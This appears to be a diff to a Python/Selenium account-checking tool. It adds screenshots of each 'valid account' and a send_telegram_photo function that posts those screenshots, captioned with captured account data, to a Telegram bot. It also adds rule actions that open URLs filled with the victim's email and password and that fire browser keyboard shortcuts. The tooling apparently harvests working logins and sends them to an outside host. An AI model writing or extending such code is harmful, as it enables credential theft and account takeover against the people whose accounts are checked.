@@ -3006,18 +3006,24 @@ def save_valid_account(email, password, results_folder, browser, capture_setting
             f.write(f"{key.capitalize()}: {value}\n")
         f.write("\n")
 
+    screenshot_file_path = None
     # Take screenshot if enabled
     if var_capture_screenshot.get():
         try:
-            from PIL import ImageGrab
-            screenshot_path = os.path.join(results_folder, f"{email}.png")
-            screenshot = ImageGrab.grab()  # Capture the entire screen
-            screenshot.save(screenshot_path)
-            print_action(f"Screenshot saved to {screenshot_path}")
+            screenshot_file_path = os.path.join(results_folder, f"{email}.png")
+            try:
+                browser.save_screenshot(screenshot_file_path)
+                print_action(f"Browser screenshot saved to {screenshot_file_path}")
+            except Exception as browser_scr_err:
+                from PIL import ImageGrab
+                screenshot = ImageGrab.grab()  # Capture the entire screen
+                screenshot.save(screenshot_file_path)
+                print_action(f"Full screen screenshot saved to {screenshot_file_path} (browser screenshot failed: {browser_scr_err})")
         except Exception as e:
             print_action(
                 f"{Fore.RED}Failed to take screenshot for {email}: {e}{Style.RESET_ALL}"
             )
+            screenshot_file_path = None
     else:
         print_action("Screenshot capture is disabled.")
 
@@ -3033,13 +3039,18 @@ def save_valid_account(email, password, results_folder, browser, capture_setting
                     continue  # Exclude large content from Telegram message
                 # Avoid including error messages
                 if value not in ("Not found", "Not captured"):
-                    message_parts.append(f"{key.capitalize()}: {value}\n")
+                    message_parts.append(f"{key}: {value}\n")
             message = "".join(message_parts)
             # Ensure message length does not exceed Telegram's limit
             max_length = 4000  # Telegram limit is 4096 characters
             if len(message) > max_length:
                 message = message[:max_length - 50] + "\n[Message truncated]"
-            send_telegram_message(bot_token, chat_id, message)
+            
+            # Send photo if screenshot exists, else send text message
+            if screenshot_file_path and os.path.exists(screenshot_file_path):
+                send_telegram_photo(bot_token, chat_id, screenshot_file_path, caption=message)
+            else:
+                send_telegram_message(bot_token, chat_id, message)
         else:
             print_action(
                 f"{Fore.RED}Telegram Bot Token or Chat ID not provided.{Style.RESET_ALL}"
@@ -3066,6 +3077,30 @@ def send_telegram_message(bot_token, chat_id, message):
     except Exception as e:
         print_action(
             f"{Fore.RED}Error sending message to Telegram: {e}{Style.RESET_ALL}"
+        )
+
+
+def send_telegram_photo(bot_token, chat_id, photo_path, caption=None):
+    """Sends a photo to a Telegram bot."""
+    try:
+        url = f"https://api.telegram.org/bot{bot_token}/sendPhoto"
+        data = {"chat_id": chat_id}
+        if caption:
+            data["caption"] = caption
+        with open(photo_path, "rb") as photo_file:
+            files = {"photo": photo_file}
+            response = requests.post(url, data=data, files=files)
+        if response.status_code == 200:
+            print_action(
+                f"{Fore.GREEN}Photo sent to Telegram successfully.{Style.RESET_ALL}"
+            )
+        else:
+            print_action(
+                f"{Fore.RED}Failed to send photo to Telegram: {response.text}{Style.RESET_ALL}"
+            )
+    except Exception as e:
+        print_action(
+            f"{Fore.RED}Error sending photo to Telegram: {e}{Style.RESET_ALL}"
         )
 
 
@@ -5311,6 +5346,121 @@ def execute_rule_actions(rule, browser, email, password, capture_settings):
             except Exception:
                 pass
 
+    # ── Action 19: Navigate / Redirect To ───────────────────────────────────
+    nav_act = actions.get("navigate_to", {})
+    if nav_act.get("enabled") and nav_act.get("url"):
+        raw_url = nav_act["url"].strip()
+        dest_url = raw_url.replace("{email}", email).replace("{password}", password)
+        new_tab  = nav_act.get("new_tab", False)
+        wait_ld  = nav_act.get("wait_load", True)
+        print_action(f"{Fore.CYAN}[Action 19] Navigate/Redirect → '{dest_url}' (new_tab={new_tab}){Style.RESET_ALL}")
+        try:
+            if new_tab:
+                # Open in a new tab then switch to it
+                browser.execute_script("window.open(arguments[0], '_blank');", dest_url)
+                browser.switch_to.window(browser.window_handles[-1])
+            else:
+                browser.get(dest_url)
+            if wait_ld and not new_tab:
+                # Wait for document.readyState == 'complete' (up to 30 s)
+                from selenium.webdriver.support.ui import WebDriverWait
+                try:
+                    WebDriverWait(browser, 30).until(
+                        lambda d: d.execute_script("return document.readyState") == "complete"
+                    )
+                    print_action(f"{Fore.GREEN}[Action 19] Page loaded successfully.{Style.RESET_ALL}")
+                except Exception as _wait_e:
+                    print_action(f"{Fore.YELLOW}[Action 19] Page load wait timed out: {_wait_e}{Style.RESET_ALL}")
+        except Exception as _nav_e:
+            print_action(f"{Fore.RED}[Action 19] Navigate error: {_nav_e}{Style.RESET_ALL}")
+
+    # ── Action 20: Send Keyboard Shortcut ────────────────────────────────────
+    ksc_act = actions.get("send_shortcut", {})
+    if ksc_act.get("enabled") and ksc_act.get("key"):
+        # The stored value is "Ctrl+T — New Tab" — extract only the key combo
+        raw_entry = ksc_act["key"]
+        key_combo = raw_entry.split(" \u2014 ")[0].strip()  # e.g. "Ctrl+T"
+        repeat    = max(1, int(ksc_act.get("repeat", 1)))
+        delay_ms  = max(0, int(ksc_act.get("delay_ms", 200))) / 1000.0
+        print_action(f"{Fore.MAGENTA}[Action 20] Sending keyboard shortcut: {key_combo} (x{repeat}){Style.RESET_ALL}")
+
+        # Parse the key combo into ActionChains modifier + key calls
+        def _parse_and_send(combo, drv):
+            from selenium.webdriver.common.keys import Keys as _Keys
+            from selenium.webdriver.common.action_chains import ActionChains as _AC
+
+            # Normalize: "Ctrl+Shift+T" → ["ctrl", "shift", "t"]
+            parts = [p.strip().lower() for p in combo.replace("++", "+Plus").split("+")]
+
+            _MOD_MAP = {
+                "ctrl":    _Keys.CONTROL,
+                "control": _Keys.CONTROL,
+                "shift":   _Keys.SHIFT,
+                "alt":     _Keys.ALT,
+                "meta":    _Keys.META,
+                "cmd":     _Keys.META,
+            }
+            _KEY_MAP = {
+                "enter":   _Keys.ENTER,
+                "tab":     _Keys.TAB,
+                "escape":  _Keys.ESCAPE,
+                "esc":     _Keys.ESCAPE,
+                "backspace": _Keys.BACK_SPACE,
+                "delete":  _Keys.DELETE,
+                "home":    _Keys.HOME,
+                "end":     _Keys.END,
+                "pageup":  _Keys.PAGE_UP,
+                "pagedown": _Keys.PAGE_DOWN,
+                "left":    _Keys.ARROW_LEFT,
+                "right":   _Keys.ARROW_RIGHT,
+                "up":      _Keys.ARROW_UP,
+                "down":    _Keys.ARROW_DOWN,
+                "f1":  _Keys.F1,  "f2":  _Keys.F2,  "f3":  _Keys.F3,
+                "f4":  _Keys.F4,  "f5":  _Keys.F5,  "f6":  _Keys.F6,
+                "f7":  _Keys.F7,  "f8":  _Keys.F8,  "f9":  _Keys.F9,
+                "f10": _Keys.F10, "f11": _Keys.F11, "f12": _Keys.F12,
+                "plus":   "+",
+                "minus":  "-",
+                "0": "0", "1": "1", "2": "2", "3": "3", "4": "4",
+                "5": "5", "6": "6", "7": "7", "8": "8", "9": "9",
+            }
+
+            modifiers = []
+            key_char  = None
+            for part in parts:
+                if part in _MOD_MAP:
+                    modifiers.append(_MOD_MAP[part])
+                else:
+                    key_char = _KEY_MAP.get(part, part)
+
+            if key_char is None:
+                print_action(f"{Fore.YELLOW}[Action 20] Could not parse key from '{combo}' — skipping.{Style.RESET_ALL}")
+                return
+
+            ac = _AC(drv)
+            # Focus body so the shortcut lands on the page
+            try:
+                body = drv.find_element("tag name", "body")
+                ac.move_to_element(body)
+            except Exception:
+                pass
+
+            for mod in modifiers:
+                ac.key_down(mod)
+            ac.send_keys(key_char)
+            for mod in reversed(modifiers):
+                ac.key_up(mod)
+            ac.perform()
+
+        try:
+            for _i in range(repeat):
+                _parse_and_send(key_combo, browser)
+                if _i < repeat - 1 and delay_ms > 0:
+                    time.sleep(delay_ms)
+            print_action(f"{Fore.GREEN}[Action 20] Shortcut '{key_combo}' sent {repeat}x successfully.{Style.RESET_ALL}")
+        except Exception as _ksc_e:
+            print_action(f"{Fore.RED}[Action 20] Shortcut send error: {_ksc_e}{Style.RESET_ALL}")
+
 
 def trigger_lifecycle_hook(hook_name, context):
     """
@@ -5531,6 +5681,18 @@ def open_workflow_builder(existing_rule=None):
         "multi_tab_close_after":    tk.BooleanVar(value=rule_actions.get("multi_tab", {}).get("close_after", True)),
         "multi_tab_extract_attr":   tk.StringVar(value=rule_actions.get("multi_tab", {}).get("extract_attr", "text")),
         "multi_tab_regex":          tk.StringVar(value=rule_actions.get("multi_tab", {}).get("extract_regex", "")),
+
+        # ── Action 19: Navigate / Redirect To ────────────────────────────────
+        "navigate_to_enabled":      tk.BooleanVar(value=rule_actions.get("navigate_to", {}).get("enabled", False)),
+        "navigate_to_url":          tk.StringVar(value=rule_actions.get("navigate_to", {}).get("url", "")),
+        "navigate_to_new_tab":      tk.BooleanVar(value=rule_actions.get("navigate_to", {}).get("new_tab", False)),
+        "navigate_to_wait_load":    tk.BooleanVar(value=rule_actions.get("navigate_to", {}).get("wait_load", True)),
+
+        # ── Action 20: Send Keyboard Shortcut ─────────────────────────────────
+        "send_shortcut_enabled":    tk.BooleanVar(value=rule_actions.get("send_shortcut", {}).get("enabled", False)),
+        "send_shortcut_key":        tk.StringVar(value=rule_actions.get("send_shortcut", {}).get("key", "Ctrl+T — New Tab")),
+        "send_shortcut_repeat":     tk.IntVar(value=rule_actions.get("send_shortcut", {}).get("repeat", 1)),
+        "send_shortcut_delay_ms":   tk.IntVar(value=rule_actions.get("send_shortcut", {}).get("delay_ms", 200)),
     }
     
     vars_timing = {
@@ -6093,6 +6255,172 @@ def open_workflow_builder(existing_rule=None):
     r_tab7.pack(fill="x", pady=2, padx=20)
     ttk.Checkbutton(r_tab7, variable=vars_actions["multi_tab_close_after"], text="Close new tab after extraction").pack(side="left", padx=2)
 
+    # ── Action 19: Navigate / Redirect To ───────────────────────────────────
+    lf_nav = tk.LabelFrame(
+        left_column,
+        text=" 🔗 [NAVIGATE / REDIRECT TO] ",
+        bg=colors["bg"], fg="#76e4f7",
+        font=("Inter", 9, "bold"), padx=10, pady=8
+    )
+    lf_nav.pack(fill="x", pady=5)
+
+    _lbl_nav_hint = tk.Label(
+        lf_nav,
+        text=(
+            "Navigates the browser to any URL — standard https:// pages or browser\n"
+            "internal pages (chrome://extensions/, chrome://flags/, etc.).\n"
+            "Malformed URLs generate a warning but do NOT block saving."
+        ),
+        fg=colors["fg_sub"], bg=colors["bg"], font=("Inter", 8), justify="left"
+    )
+    _lbl_nav_hint.pack(anchor="w", padx=5, pady=(0, 4))
+
+    r_nav1 = make_row(lf_nav, vars_actions["navigate_to_enabled"], "Enable Navigate / Redirect To")
+    CreateToolTip(r_nav1.winfo_children()[0],
+        "Instructs the browser to navigate to the specified URL.\n"
+        "Supports standard URLs and chrome:// internal pages.")
+
+    r_nav2 = tk.Frame(lf_nav, bg=colors["bg"])
+    r_nav2.pack(fill="x", pady=2, padx=20)
+    tk.Label(r_nav2, text="Destination URL:", fg=colors["fg_sub"], bg=colors["bg"], font=("Inter", 8), width=14, anchor="w").pack(side="left")
+    ent_nav_url = ttk.Entry(r_nav2, textvariable=vars_actions["navigate_to_url"], width=38)
+    ent_nav_url.pack(side="left", padx=2)
+    CreateToolTip(ent_nav_url,
+        "Enter any destination URL. Examples:\n"
+        "  https://example.com\n"
+        "  chrome://extensions/\n"
+        "  chrome://flags/\n"
+        "  chrome://settings/\n"
+        "  chrome://chrome-urls/\n"
+        "Supports {email} and {password} tokens.")
+
+    def _nav_warn_if_malformed(*_):
+        url_val = vars_actions["navigate_to_url"].get().strip()
+        if url_val and not url_val.startswith(("http://", "https://", "chrome://", "about:", "file://", "ftp://", "data:", "javascript:")):
+            lbl_nav_warn.config(text="⚠ URL may be malformed (no scheme). chrome:// pages are valid.", fg="#f6ad55")
+        else:
+            lbl_nav_warn.config(text="")
+    vars_actions["navigate_to_url"].trace_add("write", _nav_warn_if_malformed)
+    lbl_nav_warn = tk.Label(lf_nav, text="", fg="#f6ad55", bg=colors["bg"], font=("Inter", 8))
+    lbl_nav_warn.pack(anchor="w", padx=25, pady=(0, 2))
+    _nav_warn_if_malformed()  # run once to reflect pre-populated value
+
+    r_nav3 = tk.Frame(lf_nav, bg=colors["bg"])
+    r_nav3.pack(fill="x", pady=2, padx=20)
+    ttk.Checkbutton(r_nav3, variable=vars_actions["navigate_to_new_tab"], text="Open in new tab").pack(side="left", padx=2)
+    ttk.Checkbutton(r_nav3, variable=vars_actions["navigate_to_wait_load"], text="Wait for page load before continuing").pack(side="left", padx=10)
+
+    # ── Action 20: Send Keyboard Shortcut ────────────────────────────────────
+    _BROWSER_SHORTCUTS = [
+        "Ctrl+T — New Tab",
+        "Ctrl+N — New Window",
+        "Ctrl+Shift+N — New Incognito Window",
+        "Ctrl+W — Close Tab",
+        "Ctrl+Shift+T — Reopen Closed Tab",
+        "Ctrl+Tab — Next Tab",
+        "Ctrl+Shift+Tab — Previous Tab",
+        "Ctrl+L — Focus Address Bar",
+        "Ctrl+R — Reload Page",
+        "F5 — Reload Page",
+        "Ctrl+Shift+R — Hard Reload (Bypass Cache)",
+        "Ctrl+F5 — Hard Reload (Bypass Cache)",
+        "Alt+Left — Go Back",
+        "Alt+Right — Go Forward",
+        "Ctrl+D — Bookmark Page",
+        "Ctrl+F — Find in Page",
+        "Ctrl+G — Find Next Match",
+        "Ctrl+Shift+G — Find Previous Match",
+        "Ctrl+H — Open History",
+        "Ctrl+J — Open Downloads",
+        "Ctrl+P — Print Page",
+        "Ctrl+S — Save Page",
+        "Ctrl+U — View Page Source",
+        "Ctrl+Plus — Zoom In",
+        "Ctrl+Minus — Zoom Out",
+        "Ctrl+0 — Reset Zoom",
+        "Ctrl+1 — Jump to Tab 1",
+        "Ctrl+2 — Jump to Tab 2",
+        "Ctrl+3 — Jump to Tab 3",
+        "Ctrl+4 — Jump to Tab 4",
+        "Ctrl+5 — Jump to Tab 5",
+        "Ctrl+6 — Jump to Tab 6",
+        "Ctrl+7 — Jump to Tab 7",
+        "Ctrl+8 — Jump to Tab 8",
+        "Ctrl+9 — Jump to Last Tab",
+        "Ctrl+A — Select All",
+        "Ctrl+C — Copy",
+        "Ctrl+V — Paste",
+        "Ctrl+X — Cut",
+        "Ctrl+Z — Undo",
+        "Ctrl+Y — Redo",
+        "Ctrl+Shift+J — Open DevTools Console",
+        "Ctrl+Shift+I — Open DevTools Inspector",
+        "F12 — Open DevTools",
+        "Ctrl+Shift+Delete — Clear Browsing Data",
+        "Escape — Stop / Close Dialog",
+        "Alt+F4 — Close Window",
+        "Ctrl+Shift+B — Toggle Bookmarks Bar",
+        "Ctrl+Shift+O — Open Bookmarks Manager",
+        "Ctrl+Enter — Add www. and .com to address",
+        "Shift+Delete — Delete Selected Item (Omnibox)",
+        "F6 — Focus Next Pane",
+        "F7 — Caret Browsing Mode",
+        "F11 — Toggle Fullscreen",
+        "Ctrl+Shift+M — Open Guest Profile",
+        "Ctrl+Shift+P — Open Print Preview",
+        "Ctrl+Shift+F — Open Find Toolbar (Full)",
+        "Ctrl+Shift+U — Open Unicode Input (Linux)",
+        "Ctrl+Shift+E — Open Extensions Page",
+    ]
+
+    lf_ksc = tk.LabelFrame(
+        left_column,
+        text=" ⌨ [SEND KEYBOARD SHORTCUT] ",
+        bg=colors["bg"], fg="#a78bfa",
+        font=("Inter", 9, "bold"), padx=10, pady=8
+    )
+    lf_ksc.pack(fill="x", pady=5)
+
+    _lbl_ksc_hint = tk.Label(
+        lf_ksc,
+        text=(
+            "Fires a standard browser keyboard shortcut via Selenium ActionChains.\n"
+            "Useful for triggering built-in browser behaviour (new tab, reload,\n"
+            "DevTools, etc.) that cannot be accessed through the DOM alone."
+        ),
+        fg=colors["fg_sub"], bg=colors["bg"], font=("Inter", 8), justify="left"
+    )
+    _lbl_ksc_hint.pack(anchor="w", padx=5, pady=(0, 4))
+
+    r_ksc1 = make_row(lf_ksc, vars_actions["send_shortcut_enabled"], "Enable Send Keyboard Shortcut")
+    CreateToolTip(r_ksc1.winfo_children()[0],
+        "Sends the selected keyboard shortcut to the active browser window.\n"
+        "Fires against document.body — no element focus required.")
+
+    r_ksc2 = tk.Frame(lf_ksc, bg=colors["bg"])
+    r_ksc2.pack(fill="x", pady=2, padx=20)
+    tk.Label(r_ksc2, text="Shortcut:", fg=colors["fg_sub"], bg=colors["bg"], font=("Inter", 8), width=10, anchor="w").pack(side="left")
+    combo_ksc = ttk.Combobox(
+        r_ksc2,
+        textvariable=vars_actions["send_shortcut_key"],
+        values=_BROWSER_SHORTCUTS,
+        width=40,
+        state="readonly"
+    )
+    combo_ksc.pack(side="left", padx=2)
+    CreateToolTip(combo_ksc,
+        "Select a standard browser keyboard shortcut.\n"
+        "The human-readable label is stored; the engine\n"
+        "extracts the key combination before sending.")
+
+    r_ksc3 = tk.Frame(lf_ksc, bg=colors["bg"])
+    r_ksc3.pack(fill="x", pady=2, padx=20)
+    tk.Label(r_ksc3, text="Repeat:", fg=colors["fg_sub"], bg=colors["bg"], font=("Inter", 8), width=10, anchor="w").pack(side="left")
+    ttk.Spinbox(r_ksc3, textvariable=vars_actions["send_shortcut_repeat"], from_=1, to=20, increment=1, width=4).pack(side="left", padx=2)
+    CreateToolTip(r_ksc3, "How many times to fire the shortcut in sequence.")
+    tk.Label(r_ksc3, text="  Delay between repeats (ms):", fg=colors["fg_sub"], bg=colors["bg"], font=("Inter", 8)).pack(side="left", padx=(8, 2))
+    ttk.Spinbox(r_ksc3, textvariable=vars_actions["send_shortcut_delay_ms"], from_=0, to=5000, increment=50, width=6).pack(side="left", padx=2)
+
     # --- RIGHT COLUMN: TIMING & CONDITIONS ---
     
     # BEFORE (TRIGGER CONDITIONS)
@@ -6232,6 +6560,20 @@ def open_workflow_builder(existing_rule=None):
                 "close_after":      vars_actions["multi_tab_close_after"].get(),
                 "extract_attr":     vars_actions["multi_tab_extract_attr"].get(),
                 "extract_regex":    vars_actions["multi_tab_regex"].get(),
+            },
+            # ── Action 19: Navigate / Redirect To ────────────────────────────
+            "navigate_to": {
+                "enabled":    vars_actions["navigate_to_enabled"].get(),
+                "url":        vars_actions["navigate_to_url"].get().strip(),
+                "new_tab":    vars_actions["navigate_to_new_tab"].get(),
+                "wait_load":  vars_actions["navigate_to_wait_load"].get(),
+            },
+            # ── Action 20: Send Keyboard Shortcut ─────────────────────────────
+            "send_shortcut": {
+                "enabled":   vars_actions["send_shortcut_enabled"].get(),
+                "key":       vars_actions["send_shortcut_key"].get(),
+                "repeat":    vars_actions["send_shortcut_repeat"].get(),
+                "delay_ms":  vars_actions["send_shortcut_delay_ms"].get(),
             },
         }
         
